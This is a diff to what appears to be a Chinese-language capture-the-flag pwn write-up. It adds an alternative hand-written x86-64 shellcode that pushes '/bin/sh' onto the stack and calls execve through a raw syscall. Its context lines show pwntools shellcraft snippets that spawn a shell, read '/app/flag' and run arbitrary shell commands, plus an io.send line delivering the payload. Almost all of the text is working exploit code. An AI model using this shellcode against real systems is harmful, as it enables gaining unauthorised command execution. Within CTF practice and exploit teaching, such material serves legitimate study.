@@ -128,6 +128,21 @@ shellcode = asm(
     syscall
     """
 )
+或者
+shellcode = asm(
+    '''
+    xor  rsi, rsi
+    push rsi       
+    mov  rbx, 0x68732f6e69622f
+    push rbx
+    push rsp
+    pop  rdi      
+    push 0x3b
+    pop  rax         
+    cdq               
+    syscall
+    '''
+)
 '''
 shellcode = asm(shellcraft.sh())
 io.send(b"\x0f\x05" + b"\x90\x90" + shellcode)
@@ -154,7 +169,6 @@ print(base64.b64encode(asm(src)).decode())
 ```
 
 2. cat
-
 ```python
 src = shellcraft.amd64.linux.cat('/app/flag')
 
@@ -184,7 +198,6 @@ src = shellcraft.amd64.linux.execve('/bin/sh', ['/bin/sh', '-c', 'pwd'], 0)
 cmd = "cd .. && ls -la"
 src = shellcraft.amd64.linux.execve('/bin/sh', ['/bin/sh', '-c', cmd], 0)
 ```
-
 ### 完整EXP
 
 ```python
